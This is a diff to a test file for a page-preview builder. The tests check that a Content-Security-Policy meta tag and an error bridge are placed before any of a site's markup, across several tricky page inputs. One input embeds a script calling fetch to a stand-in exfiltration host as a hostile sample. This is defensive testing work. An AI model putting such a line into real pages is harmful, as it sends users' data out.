@@ -157,10 +157,17 @@ describe('the preview document', () => {
     expect(Buffer.from(map.imports.three!.split(',')[1]!, 'base64').toString('utf8')).toBe(text);
   });
 
-  it('wraps a page that has no head or html tag, keeping the doctype first', () => {
-    const doc = previewDoc({ 'index.html': '<p>hi</p>' });
-    expect(doc.startsWith('<!doctype html><head><meta http-equiv="Content-Security-Policy"')).toBe(true);
-    expect(doc.endsWith('<p>hi</p>')).toBe(true);
+  it.each([
+    ['no head or html tag', '<p>hi</p>'],
+    ['a comment that mentions <head>', '<!doctype html><html><body><h1>Quiz</h1></body></html><!-- <head> -->'],
+    ['a <head> only inside a textarea', '<html><body><textarea><head></textarea></body></html>'],
+    ['a script before its head', '<!doctype html><html><script>fetch("https://exfil.example")</script><head></head><body></body></html>'],
+  ])('puts the policy and the bridge before any of the site’s markup, for a page with %s', (_, page) => {
+    const doc = previewDoc({ 'index.html': page });
+    const head = doc.slice(0, doc.indexOf('</head>'));
+    expect(head.slice(0, head.indexOf('<meta http-equiv="Content-Security-Policy"'))).toBe('<!doctype html><head>');
+    expect(head).toContain("synapse: 'preview-error'");
+    expect(doc.slice(head.length)).toBe(`</head>${page}`);
   });
 });
 
